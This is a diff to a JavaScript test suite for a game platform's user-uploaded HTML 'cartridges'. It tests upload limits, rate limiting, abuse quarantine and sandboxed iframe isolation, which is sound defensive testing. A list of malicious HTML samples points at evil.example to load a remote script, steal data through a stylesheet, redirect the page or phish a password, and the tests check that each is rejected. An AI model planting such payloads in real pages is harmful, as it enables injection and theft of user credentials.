@@ -1,22 +1,28 @@
 /**
  * NexoraPlay Sprint 6 Verification Suite: Zero-Ops BYOG AI Cartridge Deck
  *
- * Real Playwright Chromium + Node verification (zero padded tests, zero inline mocks):
- *  1. Hostile Cartridge Air-Gap Isolation: verifies fetch('https://example.com/steal'),
- *     window.parent.document, localStorage, <form> submit, <base>, and <meta http-equiv="refresh">
- *     are 100% blocked inside the 'null'-origin sandboxed iframe with 0 external network requests.
- *  2. Built-in Three.js Demo Cartridge: verifies `import * as THREE from 'three'` resolves via
- *     `/vendor/three.module.min.js` inside 'null' origin and renders WebGL with 0 external requests.
- *  3. Tier 1 `#cart=` < 1,800-char URL share round-trip via auto-redirect to `/cartridge/shared`.
- *  4. IndexedDB `.nxvault` backup export / clear / restore round-trip.
- *  5. Offline WebCrypto Ed25519 `supporterKey.js` valid vs tampered payload/signature verification.
- *  6. `CartridgeStudioModal` WAI-ARIA FocusTrap + Escape opener focus restoration.
- *  7. Cloudflare Pages Function `functions/api/cart/[[id]].js` (64 KB ceiling, static HTML check,
- *     SHA-256 ID, 5/hr/IP rate limit, and immutable 1-year Cache-Control header).
+ * Real Playwright Chromium + SQLite (`node:sqlite`) Edge Worker verification:
+ *  1. Offline WebCrypto Ed25519 `supporterKey.js` valid vs tampered payload/signature verification.
+ *  2. Cloudflare Pages Functions (`/api/cart/[[id]].js`, `/api/cart/report.js`, `/c/[[id]].js`)
+ *     against real SQLite D1 migrations (0001..0003):
+ *     - Honest 503 unbound DB + strict Origin gate
+ *     - OOM DoS streaming 66 KB body abort (413) & Content-Length fast reject
+ *     - Strict HTML safety checks (external <script src>, <link href>, <form action>, CSP meta)
+ *     - 16-char SHA-256 ID, O(1) meta_counters, duplicate upload without rate-limit burn
+ *     - Revocable CDN Cache-Control (max-age=300, stale-while-revalidate=86400)
+ *     - 3-unique-reporter auto-quarantine (/api/cart/report) + 404 on /api/cart/:id & /c/:id
+ *     - /c/:id 404 + X-Robots-Tag: noindex, nofollow + CSP headers
+ *  3. Static validator & Tier 1 `#cart=` < 1,800-char URL share round-trip.
+ *  4. Hostile Cartridge Air-Gap Isolation inside `'null'`-origin iframe (0 external requests).
+ *  5. Built-in Three.js Demo Cartridge resolving `/vendor/three.module.min.js`.
+ *  6. Tier 1 URL share, IndexedDB `.nxvault` backup/restore, Gold Key & FocusTrap modal.
+ *  7. Red-Team CSP smuggling & Touch Pad single-keydown invariants.
  */
 
 import assert from 'node:assert/strict';
+import fs from 'node:fs';
 import path from 'node:path';
+import { DatabaseSync } from 'node:sqlite';
 import { fileURLToPath } from 'node:url';
 import { chromium } from '@playwright/test';
 import { createServer } from 'vite';
@@ -28,17 +34,93 @@ import {
   decodeCartridgeHash
 } from '../portal/cartridge/cartridgeValidator.js';
 import {
-  onRequestGet,
-  onRequestPost,
+  CARTRIDGE_CACHE_CONTROL,
+  onRequestGet as cartGet,
+  onRequestPost as cartPost,
   __resetFallbackForTests
 } from '../functions/api/cart/[[id]].js';
+import {
+  onRequestPost as cartReportPost,
+  onRequestGet as cartReportGet
+} from '../functions/api/cart/report.js';
+import {
+  onRequestGet as cartridgePageGet
+} from '../functions/c/[[id]].js';
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const ROOT_DIR = path.resolve(__dirname, '..');
+const PROD_ORIGIN = 'https://nexoraplay.pages.dev';
 
 // Real Ed25519-signed token matching OFFICIAL_SUPPORTER_PUBLIC_KEY_SPKI_B64 (private key stored offline in .secrets/)
 const VALID_GOLD_SUPPORTER_KEY =
   'NXGOLD-eyJ0aWVyIjoiZ29sZCIsImhvbGRlciI6IkZvdW5kaW5nIFN1cHBvcnRlciIsImlzc3VlZCI6IjIwMjYtMTItMDMiLCJqdGkiOiJiYjM5ZjAyNGVlZWMiLCJ2IjoxfQ.8unStCFS4A238ZYTMLaorCnDfc_itZ_cKe0EUmSe9BXxUsDMebTr8K-f3di2Z355hzyd9QNbhxOTAzFLlcClBA';
+
+function createSqliteD1Adapter() {
+  const sqlite = new DatabaseSync(':memory:');
+  for (const rel of [
+    'migrations/0001_cartridges_and_scores.sql',
+    'migrations/0002_scores_indexes_and_integrity.sql',
+    'migrations/0003_best_scores_and_moderation.sql'
+  ]) {
+    sqlite.exec(fs.readFileSync(path.join(ROOT_DIR, rel), 'utf8'));
+  }
+
+  const executedQueries = [];
+  return {
+    sqlite,
+    executedQueries,
+    prepare(sql) {
+      const normalized = sql.replace(/\s+/g, ' ').trim();
+      return {
+        bind(...params) {
+          return {
+            async first() {
+              executedQueries.push({ sql: normalized, params });
+              const row = sqlite.prepare(normalized).get(...params);
+              return row === undefined ? null : { ...row };
+            },
+            async all() {
+              executedQueries.push({ sql: normalized, params });
+              const results = sqlite.prepare(normalized).all(...params).map(r => ({ ...r }));
+              return { success: true, results };
+            },
+            async run() {
+              executedQueries.push({ sql: normalized, params });
+              const info = sqlite.prepare(normalized).run(...params);
+              return {
+                success: true,
+                meta: {
+                  changes: Number(info.changes || 0),
+                  last_row_id: Number(info.lastInsertRowid || 0)
+                }
+              };
+            }
+          };
+        }
+      };
+    }
+  };
+}
+
+function createAssetsMock() {
+  const indexHtml = fs.readFileSync(path.join(ROOT_DIR, 'index.html'), 'utf8');
+  const notFoundHtml = fs.readFileSync(path.join(ROOT_DIR, 'public/404.html'), 'utf8');
+  return {
+    async fetch(req) {
+      const u = new URL(req.url);
+      if (u.pathname === '/404.html') {
+        return new Response(notFoundHtml, {
+          status: 200,
+          headers: { 'Content-Type': 'text/html; charset=utf-8' }
+        });
+      }
+      return new Response(indexHtml, {
+        status: 200,
+        headers: { 'Content-Type': 'text/html; charset=utf-8' }
+      });
+    }
+  };
+}
 
 console.log('===================================================================');
 console.log('  NEXORA PLAY SPRINT 6: BYOG AI CARTRIDGE SECURITY & DECK SUITE    ');
@@ -91,90 +173,318 @@ try {
   });
 
   // ---------------------------------------------------------------------------
-  // 2. Cloudflare Pages Function `/api/cart/[[id]].js` Edge Persistence & Rate Limit
+  // 2. Cloudflare Edge Cartridge Persistence, OOM Guard, Moderation & /c/:id
   // ---------------------------------------------------------------------------
-  await runCheck('Cloudflare /api/cart/[[id]].js: unbound DB fails closed (503), fallback tests 64 KB cap, compression, SHA-256 ID & 5/hr/IP limit', async () => {
+  await runCheck('Cloudflare /api/cart, /api/cart/report & /c/:id: 503 unbound, OOM 413 abort, strict HTML, deduplication, quarantine & 404', async () => {
     __resetFallbackForTests();
+    const db = createSqliteD1Adapter();
+    const assets = createAssetsMock();
+    const prodEnv = { DB: db, ASSETS: assets, RATE_LIMIT_SALT: 'cart-salt-2026' };
     const sampleHtml = '<!DOCTYPE html><html><head><title>Edge Pong</title></head><body><canvas id="c"></canvas><script>console.log(1)</script></body></html>';
 
-    // Production behavior with unbound DB: must fail closed with HTTP 503 instead of minting dead ephemeral URLs
-    const unboundReq = new Request('https://nexoraplay.pages.dev/api/cart', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.10' },
-      body: JSON.stringify({ title: 'Edge Pong', author: 'Tester', html: sampleHtml })
+    // Unbound DB fails closed with HTTP 503
+    const unboundPost = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.10' },
+        body: JSON.stringify({ title: 'Edge Pong', author: 'Tester', html: sampleHtml })
+      }),
+      env: {}
     });
-    const unboundRes = await onRequestPost({ request: unboundReq, env: {} });
-    assert.strictEqual(unboundRes.status, 503, 'Unbound env.DB without ALLOW_EPHEMERAL_FALLBACK must return HTTP 503');
+    assert.strictEqual(unboundPost.status, 503);
+    assert.strictEqual(unboundPost.headers.get('Cache-Control'), 'no-store');
 
-    // Valid POST with explicit test fallback enabled
-    const fallbackEnv = { ALLOW_EPHEMERAL_FALLBACK: 'true' };
-    const postReq = new Request('https://nexoraplay.pages.dev/api/cart', {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json',
-        'CF-Connecting-IP': '203.0.113.10'
-      },
-      body: JSON.stringify({ title: 'Edge Pong', author: 'Tester', html: sampleHtml })
+    const unboundGet = await cartGet({
+      request: new Request(`${PROD_ORIGIN}/api/cart/abcdefghijklmnop`),
+      env: {},
+      params: { id: ['abcdefghijklmnop'] }
     });
-    const postRes = await onRequestPost({ request: postReq, env: fallbackEnv });
-    assert.strictEqual(postRes.status, 201, 'Valid cartridge upload must return HTTP 201');
+    assert.strictEqual(unboundGet.status, 503);
+
+    // Missing Origin on prod URL rejected with 403
+    const missingOriginRes = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.10' },
+        body: JSON.stringify({ html: sampleHtml })
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual(missingOriginRes.status, 403);
+
+    // OOM DoS check 1: Oversized Content-Length aborts BEFORE reading stream
+    let streamTouched = false;
+    const neverReadStream = new ReadableStream(
+      {
+        pull() {
+          streamTouched = true;
+          return new Promise(() => {});
+        }
+      },
+      new CountQueuingStrategy({ highWaterMark: 0 })
+    );
+    const clAbortRes = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
+        method: 'POST',
+        duplex: 'half',
+        headers: {
+          'Content-Type': 'application/json',
+          'Content-Length': String(200 * 1024),
+          Origin: PROD_ORIGIN,
+          'CF-Connecting-IP': '203.0.113.11'
+        },
+        body: neverReadStream
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual(clAbortRes.status, 413, 'Oversized Content-Length must return HTTP 413 immediately');
+    assert.strictEqual(streamTouched, false, 'Oversized Content-Length must NOT consume request body stream');
+
+    // OOM DoS check 2: Streaming body > 66 KB without Content-Length aborts early at 413
+    let chunksSent = 0;
+    let streamCanceled = false;
+    const hugeChunkStream = new ReadableStream(
+      {
+        pull(controller) {
+          if (chunksSent < 20) {
+            chunksSent++;
+            controller.enqueue(new Uint8Array(8192).fill(65));
+          } else {
+            controller.close();
+          }
+        },
+        cancel() {
+          streamCanceled = true;
+        }
+      },
+      new CountQueuingStrategy({ highWaterMark: 0 })
+    );
+    const streamAbortRes = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
+        method: 'POST',
+        duplex: 'half',
+        headers: {
+          'Content-Type': 'application/json',
+          Origin: PROD_ORIGIN,
+          'CF-Connecting-IP': '203.0.113.11'
+        },
+        body: hugeChunkStream
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual(streamAbortRes.status, 413, 'Streaming body > 66 KB must abort with HTTP 413');
+    assert.ok(chunksSent <= 10, `Reader must abort right after 66 KB without buffering all 20 chunks (pulled ${chunksSent})`);
+    assert.strictEqual(streamCanceled, true, 'Reader must cancel oversized stream');
+
+    // Strict HTML safety checks (blocks <base>, meta refresh, CSP meta, external <script src>, external <link>, external <form action>)
+    const maliciousPayloads = [
+      '<!DOCTYPE html><head><base href="https://evil.example/"></head><canvas></canvas>',
+      '<!DOCTYPE html><head><meta http-equiv="refresh" content="0;url=https://evil.example"></head><canvas></canvas>',
+      '<!DOCTYPE html><head><meta http-equiv="Content-Security-Policy" content="default-src *"></head><canvas></canvas>',
+      '<!DOCTYPE html><head><script src="https://evil.example/pwn.js"></script></head><canvas></canvas>',
+      '<!DOCTYPE html><head><link href="https://evil.example/steal.css" rel="stylesheet"></head><canvas></canvas>',
+      '<!DOCTYPE html><body><form action="https://evil.example/phish"><input name="pw"></form><canvas></canvas></body>'
+    ];
+    for (const html of maliciousPayloads) {
+      const badRes = await cartPost({
+        request: new Request(`${PROD_ORIGIN}/api/cart`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.12' },
+          body: JSON.stringify({ html })
+        }),
+        env: prodEnv
+      });
+      assert.strictEqual(badRes.status, 400, `Malicious HTML must be rejected with 400: ${html}`);
+    }
+
+    // Valid upload creates 16-char hash ID and increments meta_counters via trigger (no SELECT COUNT(*))
+    const postRes = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.10' },
+        body: JSON.stringify({ title: 'Edge Pong', author: 'Tester', html: sampleHtml })
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual(postRes.status, 201);
     const created = await postRes.json();
     assert.strictEqual(created.ok, true);
-    assert.ok(/^[A-Za-z0-9_-]{12}$/.test(created.id), `Expected 12-char SHA-256 base64url ID (got: ${created.id})`);
+    assert.strictEqual(created.storage, 'd1');
+    assert.ok(/^[A-Za-z0-9_-]{16}$/.test(created.id), `Expected 16-char SHA-256 base64url ID (got: ${created.id})`);
 
-    // GET returns immutable 1-year Cache-Control header
-    const getReq = new Request(`https://nexoraplay.pages.dev/api/cart/${created.id}`);
-    const getRes = await onRequestGet({ request: getReq, env: fallbackEnv, params: { id: [created.id] } });
-    assert.strictEqual(getRes.status, 200, 'GET /api/cart/:id must return HTTP 200');
-    assert.strictEqual(
-      getRes.headers.get('Cache-Control'),
-      'public, max-age=31536000, immutable',
-      'GET /api/cart/:id must set immutable 1-year Cache-Control'
+    const metaRow = db.sqlite.prepare("SELECT val FROM meta_counters WHERE key = 'cartridges_total'").get();
+    assert.strictEqual(Number(metaRow.val), 1, 'meta_counters trigger must track cartridges_total = 1');
+    assert.ok(
+      !db.executedQueries.some(q => q.sql.startsWith('SELECT COUNT(*) AS cnt FROM cartridges')),
+      'Full-table SELECT COUNT(*) FROM cartridges must be replaced by meta_counters'
     );
+
+    // Duplicate upload of identical HTML returns 200 deduplicated WITHOUT consuming rate limit
+    const dupRes = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.10' },
+        body: JSON.stringify({ title: 'Edge Pong', author: 'Tester', html: sampleHtml })
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual(dupRes.status, 200);
+    const dupJson = await dupRes.json();
+    assert.strictEqual(dupJson.deduplicated, true);
+    assert.strictEqual(dupJson.id, created.id);
+
+    // GET /api/cart/:id returns revocable Cache-Control (NOT 1-year immutable)
+    const getRes = await cartGet({
+      request: new Request(`${PROD_ORIGIN}/api/cart/${created.id}`),
+      env: prodEnv,
+      params: { id: [created.id] }
+    });
+    assert.strictEqual(getRes.status, 200);
+    assert.strictEqual(getRes.headers.get('Cache-Control'), CARTRIDGE_CACHE_CONTROL);
+    assert.ok(!getRes.headers.get('Cache-Control').includes('immutable'), 'UGC cartridge cache must be revocable');
     const fetched = await getRes.json();
     assert.strictEqual(fetched.html, sampleHtml);
-    assert.strictEqual(fetched.title, 'Edge Pong');
 
-    // Reject payload > 64 KB
-    const oversizedHtml = '<!DOCTYPE html><html><body><canvas></canvas><!-- ' + 'A'.repeat(66 * 1024) + ' --></body></html>';
-    const bigReq = new Request('https://nexoraplay.pages.dev/api/cart', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.11' },
-      body: JSON.stringify({ html: oversizedHtml })
+    // /c/:id shell: valid active ID -> 200 + X-Robots-Tag: noindex, nofollow + CSP; invalid/missing -> 404 + noindex
+    const validPageRes = await cartridgePageGet({
+      request: new Request(`${PROD_ORIGIN}/c/${created.id}`),
+      env: prodEnv,
+      params: { id: [created.id] }
     });
-    const bigRes = await onRequestPost({ request: bigReq, env: fallbackEnv });
-    assert.ok([400, 413].includes(bigRes.status), `Oversized >64KB payload must be rejected (got HTTP ${bigRes.status})`);
+    assert.strictEqual(validPageRes.status, 200);
+    assert.strictEqual(validPageRes.headers.get('X-Robots-Tag'), 'noindex, nofollow');
+    assert.ok((validPageRes.headers.get('Content-Security-Policy') || '').includes("object-src 'none'"));
+    const validHtml = await validPageRes.text();
+    assert.ok(validHtml.includes('Edge Pong by Tester'));
+    assert.ok(validHtml.includes('name="robots" content="noindex, nofollow"'));
 
-    // Reject <base> or <meta http-equiv="refresh">
-    const badMetaReq = new Request('https://nexoraplay.pages.dev/api/cart', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.12' },
-      body: JSON.stringify({ html: '<!DOCTYPE html><head><meta http-equiv="refresh" content="0;url=https://evil.example"></head><canvas></canvas>' })
+    const invalidPageRes = await cartridgePageGet({
+      request: new Request(`${PROD_ORIGIN}/c/bad!`),
+      env: prodEnv,
+      params: { id: ['bad!'] }
     });
-    const badMetaRes = await onRequestPost({ request: badMetaReq, env: fallbackEnv });
-    assert.strictEqual(badMetaRes.status, 400, 'Static HTML check must reject meta refresh');
+    assert.strictEqual(invalidPageRes.status, 404, 'Malformed /c/bad! must return HTTP 404');
+    assert.strictEqual(invalidPageRes.headers.get('X-Robots-Tag'), 'noindex, nofollow');
 
-    // Enforce 5/hr/IP rate limit (203.0.113.10 already used 1 above -> 4 more succeed, 6th returns 429)
+    const missingPageRes = await cartridgePageGet({
+      request: new Request(`${PROD_ORIGIN}/c/missing_id_123456`),
+      env: prodEnv,
+      params: { id: ['missing_id_123456'] }
+    });
+    assert.strictEqual(missingPageRes.status, 404, 'Missing /c/:id must return HTTP 404');
+    assert.strictEqual(missingPageRes.headers.get('X-Robots-Tag'), 'noindex, nofollow');
+
+    // GET /api/cart/report returns 405
+    const reportGetRes = await cartReportGet();
+    assert.strictEqual(reportGetRes.status, 405);
+
+    // Community abuse report auto-quarantine after 3 unique IP hashes (same IP twice counts once!)
+    const r1 = await cartReportPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart/report`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '198.51.100.1' },
+        body: JSON.stringify({ cartridgeId: created.id, reason: 'Phishing test' })
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual(r1.status, 200);
+    assert.strictEqual((await r1.json()).quarantined, false);
+
+    // Duplicate report from same IPv4 or same IPv6 /64 does NOT advance count
+    const r1Dup = await cartReportPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart/report`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '198.51.100.1' },
+        body: JSON.stringify({ cartridgeId: created.id, reason: 'Duplicate vote' })
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual((await r1Dup.json()).uniqueReports, 1);
+
+    const r2 = await cartReportPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart/report`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '2001:db8:9999:1::1' },
+        body: JSON.stringify({ cartridgeId: created.id, reason: 'DMCA' })
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual((await r2.json()).uniqueReports, 2);
+
+    // Same IPv6 /64 SLAAC rotation does NOT advance count to 3!
+    const r2Slaac = await cartReportPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart/report`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '2001:db8:9999:1:aaaa:bbbb:cccc:dddd' },
+        body: JSON.stringify({ cartridgeId: created.id, reason: 'SLAAC spoof' })
+      }),
+      env: prodEnv
+    });
+    const r2SlaacJson = await r2Slaac.json();
+    assert.strictEqual(r2SlaacJson.uniqueReports, 2);
+    assert.strictEqual(r2SlaacJson.quarantined, false);
+
+    // 3rd unique reporter triggers auto-quarantine
+    const r3 = await cartReportPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart/report`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.200' },
+        body: JSON.stringify({ cartridgeId: created.id, reason: 'Confirmed abuse' })
+      }),
+      env: prodEnv
+    });
+    const r3Json = await r3.json();
+    assert.strictEqual(r3Json.uniqueReports, 3);
+    assert.strictEqual(r3Json.quarantined, true);
+    assert.strictEqual(r3Json.status, 'quarantined');
+
+    // Quarantined cartridge returns 404 on BOTH /api/cart/:id and /c/:id, and 403 on re-upload
+    const quarantinedApiGet = await cartGet({
+      request: new Request(`${PROD_ORIGIN}/api/cart/${created.id}`),
+      env: prodEnv,
+      params: { id: [created.id] }
+    });
+    assert.strictEqual(quarantinedApiGet.status, 404);
+
+    const quarantinedPageGet = await cartridgePageGet({
+      request: new Request(`${PROD_ORIGIN}/c/${created.id}`),
+      env: prodEnv,
+      params: { id: [created.id] }
+    });
+    assert.strictEqual(quarantinedPageGet.status, 404);
+    assert.strictEqual(quarantinedPageGet.headers.get('X-Robots-Tag'), 'noindex, nofollow');
+
+    const reuploadBlocked = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.201' },
+        body: JSON.stringify({ html: sampleHtml })
+      }),
+      env: prodEnv
+    });
+    assert.strictEqual(reuploadBlocked.status, 403);
+
+    // Enforce 5/hr/IP rate limit (203.0.113.10 uploaded 1 unique above + 1 dup -> 4 more unique succeed, 6th returns 429)
     for (let i = 0; i < 4; i++) {
-      const r = await onRequestPost({
-        request: new Request('https://nexoraplay.pages.dev/api/cart', {
+      const r = await cartPost({
+        request: new Request(`${PROD_ORIGIN}/api/cart`, {
           method: 'POST',
-          headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.10' },
+          headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.10' },
           body: JSON.stringify({ html: `<!DOCTYPE html><canvas></canvas><script>// ${i}</script>` })
         }),
-        env: fallbackEnv
+        env: prodEnv
       });
       assert.strictEqual(r.status, 201, `Upload ${i + 2}/5 should succeed`);
     }
-    const sixthRes = await onRequestPost({
-      request: new Request('https://nexoraplay.pages.dev/api/cart', {
+    const sixthRes = await cartPost({
+      request: new Request(`${PROD_ORIGIN}/api/cart`, {
         method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.10' },
+        headers: { 'Content-Type': 'application/json', Origin: PROD_ORIGIN, 'CF-Connecting-IP': '203.0.113.10' },
         body: JSON.stringify({ html: '<!DOCTYPE html><canvas></canvas><script>// 6th</script>' })
       }),
-      env: fallbackEnv
+      env: prodEnv
     });
-    assert.strictEqual(sixthRes.status, 429, '6th upload within 1 hour from same IP must return HTTP 429');
+    assert.strictEqual(sixthRes.status, 429, '6th unique upload within 1 hour from same IP must return HTTP 429');
     __resetFallbackForTests();
   });
 
@@ -290,7 +600,6 @@ try {
         if (evt.defaultPrevented) {
           report.formSubmitBlocked = true;
         }
-        // Also attempt raw programmatic submit (sandbox omits allow-forms AND CSP sets form-action 'none')
         try { form.submit(); } catch (_) { report.formSubmitBlocked = true; }
       } catch (e) {
         report.formSubmitBlocked = true;
@@ -322,21 +631,17 @@ try {
       };
     });
 
-    assert.strictEqual(frameAttrs.sandbox, 'allow-scripts allow-pointer-lock', 'Cartridge iframe must enforce exact air-gapped sandbox flags');
-    assert.strictEqual(frameAttrs.referrerPolicy, 'no-referrer', 'Cartridge iframe must set referrerpolicy="no-referrer"');
-    assert.ok(frameAttrs.pillText.includes('Air-Gapped Sandbox'), 'Header pill must warn players of Air-Gapped Sandbox');
-    assert.strictEqual(frameAttrs.report.origin, 'null', 'Cartridge must execute inside opaque "null" origin');
-    assert.strictEqual(frameAttrs.report.parentDocumentBlocked, true, 'window.parent.document access must be blocked');
-    assert.strictEqual(frameAttrs.report.localStorageBlocked, true, 'localStorage access must be blocked inside null origin');
-    assert.strictEqual(frameAttrs.report.fetchBlocked, true, 'External fetch("https://example.com/steal") must be blocked by CSP');
-    assert.strictEqual(frameAttrs.report.formSubmitBlocked, true, '<form> submission must be blocked');
-    assert.strictEqual(frameAttrs.report.baseCount, 0, '<base> tag must be stripped');
-    assert.strictEqual(frameAttrs.report.refreshMetaCount, 0, '<meta http-equiv="refresh"> must be stripped');
-    assert.strictEqual(
-      externalRequests.length,
-      0,
-      `Zero external network requests allowed from hostile cartridge (got: ${externalRequests.join(', ')})`
-    );
+    assert.strictEqual(frameAttrs.sandbox, 'allow-scripts allow-pointer-lock');
+    assert.strictEqual(frameAttrs.referrerPolicy, 'no-referrer');
+    assert.ok(frameAttrs.pillText.includes('Air-Gapped Sandbox'));
+    assert.strictEqual(frameAttrs.report.origin, 'null');
+    assert.strictEqual(frameAttrs.report.parentDocumentBlocked, true);
+    assert.strictEqual(frameAttrs.report.localStorageBlocked, true);
+    assert.strictEqual(frameAttrs.report.fetchBlocked, true);
+    assert.strictEqual(frameAttrs.report.formSubmitBlocked, true);
+    assert.strictEqual(frameAttrs.report.baseCount, 0);
+    assert.strictEqual(frameAttrs.report.refreshMetaCount, 0);
+    assert.strictEqual(externalRequests.length, 0);
 
     await context.close();
   });
@@ -386,15 +691,15 @@ try {
       flagshipsCount: document.querySelectorAll('#cartridge-flagships-grid .game-card').length
     }));
 
-    assert.ok(vendorResponses.length >= 1, 'Demo cartridge must load /vendor/three.module.min.js');
-    assert.strictEqual(vendorResponses[0].status, 200, '/vendor/three.module.min.js must respond HTTP 200');
-    assert.strictEqual(vendorResponses[0].acao, '*', '/vendor/three.module.min.js must include Access-Control-Allow-Origin: *');
-    assert.ok(threeState.ready && threeState.ready.revision, 'Three.js module must report valid THREE.REVISION inside null origin');
-    assert.strictEqual(threeState.ready.renderer, 'webgl', 'Demo cartridge must initialize WebGLRenderer');
-    assert.ok(threeState.ready.width > 0 && threeState.ready.height > 0, 'WebGL canvas must render non-zero dimensions');
-    assert.ok(threeState.flagshipsCount >= 4, 'CartridgePlay must render Trending Official Flagships shelf below stage');
-    assert.strictEqual(pageErrors.length, 0, `Zero uncaught pageerrors allowed (got: ${pageErrors.join('; ')})`);
-    assert.strictEqual(externalRequests.length, 0, `Zero external network requests allowed (got: ${externalRequests.join(', ')})`);
+    assert.ok(vendorResponses.length >= 1);
+    assert.strictEqual(vendorResponses[0].status, 200);
+    assert.strictEqual(vendorResponses[0].acao, '*');
+    assert.ok(threeState.ready && threeState.ready.revision);
+    assert.strictEqual(threeState.ready.renderer, 'webgl');
+    assert.ok(threeState.ready.width > 0 && threeState.ready.height > 0);
+    assert.ok(threeState.flagshipsCount >= 4);
+    assert.strictEqual(pageErrors.length, 0);
+    assert.strictEqual(externalRequests.length, 0);
 
     await context.close();
   });
@@ -419,7 +724,6 @@ try {
     await page.goto(`${baseUrl}/`, { waitUntil: 'domcontentloaded' });
     await page.waitForSelector('#header-byog-btn');
 
-    // A) CartridgeStudioModal FocusTrap + Escape focus restoration
     await page.focus('#header-byog-btn');
     await page.keyboard.press('Enter');
     await page.waitForSelector('#cartridge-studio-modal:not(.hidden)', { timeout: 5000 });
@@ -437,33 +741,29 @@ try {
     assert.strictEqual(modalOpened.role, 'dialog');
     assert.strictEqual(modalOpened.ariaModal, 'true');
     assert.strictEqual(modalOpened.openerExpanded, 'true');
-    assert.strictEqual(modalOpened.focusInsideModal, true, 'Opening CartridgeStudioModal must trap focus inside dialog');
+    assert.strictEqual(modalOpened.focusInsideModal, true);
 
-    // Verify Shift+Tab wraps inside modal (never leaks out to background)
     await page.keyboard.press('Shift+Tab');
     const stillInsideAfterShiftTab = await page.evaluate(() => {
       const m = document.getElementById('cartridge-studio-modal');
       return Boolean(m && m.contains(document.activeElement));
     });
-    assert.strictEqual(stillInsideAfterShiftTab, true, 'Shift+Tab must remain trapped inside CartridgeStudioModal');
+    assert.strictEqual(stillInsideAfterShiftTab, true);
 
-    // Activate real Ed25519 Gold Supporter Key via UI inside modal
     await page.fill('#byog-gold-key-input', VALID_GOLD_SUPPORTER_KEY);
     await page.click('#byog-gold-key-btn');
     await page.waitForFunction(() => document.body.classList.contains('gold-cabinet-unlocked'), null, { timeout: 4000 });
 
-    // Escape closes modal and restores focus cleanly to #header-byog-btn
     await page.keyboard.press('Escape');
     const afterEscape = await page.evaluate(() => ({
       hidden: document.getElementById('cartridge-studio-modal')?.classList.contains('hidden'),
       openerExpanded: document.getElementById('header-byog-btn')?.getAttribute('aria-expanded'),
       activeId: document.activeElement?.id
     }));
-    assert.strictEqual(afterEscape.hidden, true, 'Escape must hide CartridgeStudioModal');
-    assert.strictEqual(afterEscape.openerExpanded, 'false', 'Escape must reset #header-byog-btn aria-expanded="false"');
-    assert.strictEqual(afterEscape.activeId, 'header-byog-btn', 'Escape must restore focus cleanly to #header-byog-btn');
+    assert.strictEqual(afterEscape.hidden, true);
+    assert.strictEqual(afterEscape.openerExpanded, 'false');
+    assert.strictEqual(afterEscape.activeId, 'header-byog-btn');
 
-    // B) IndexedDB `.nxvault` Export -> Clear -> Restore round-trip
     const vaultRoundTrip = await page.evaluate(async () => {
       const vault = await import('/portal/cartridge/cartridgeVault.js');
       await vault.clearVault();
@@ -490,14 +790,13 @@ try {
         titles: restored.map(c => c.title).sort()
       };
     });
-    assert.strictEqual(vaultRoundTrip.emptyCount, 0, 'Vault must clear cleanly before restore');
-    assert.strictEqual(vaultRoundTrip.restoredCount, 2, 'Restore must recover both cartridges');
+    assert.strictEqual(vaultRoundTrip.emptyCount, 0);
+    assert.strictEqual(vaultRoundTrip.restoredCount, 2);
     assert.deepStrictEqual(vaultRoundTrip.titles, ['Drift Maze', 'Star Hopper']);
 
-    // C) Tier 1 `#cart=` < 1,800-char URL share round-trip via boot auto-routing
